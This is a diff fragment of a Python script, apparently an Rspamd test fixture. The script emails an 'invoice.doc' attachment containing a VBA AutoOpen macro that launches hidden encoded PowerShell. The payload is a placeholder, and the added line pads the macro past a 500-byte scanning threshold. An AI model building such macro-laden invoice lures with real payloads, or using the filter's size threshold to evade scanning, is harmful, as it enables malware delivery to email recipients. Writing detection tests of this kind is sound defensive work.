@@ -252,7 +252,7 @@ import sys
 from email.message import EmailMessage
 m = EmailMessage(); m["From"], m["To"], m["Subject"] = sys.argv[1], sys.argv[2], "invoice"
 m.set_content("see attached")
-vba = b"Attribute VB_Name = \"Module1\"\nSub AutoOpen()\n  Dim x\n  x = Shell(\"cmd.exe /c powershell -enc AAAA\", vbHide)\nEnd Sub\n"
+vba = b"Attribute VB_Name = \"Module1\"\nSub AutoOpen()\n  Dim x\n  x = Shell(\"cmd.exe /c powershell -enc AAAA\", vbHide)\nEnd Sub\n" + b"' padding: Rspamd skips parts under 500 bytes\n" * 20
 m.add_attachment(vba, maintype="application", subtype="msword", filename="invoice.doc")
 sys.stdout.write(m.as_string())
 EOF2
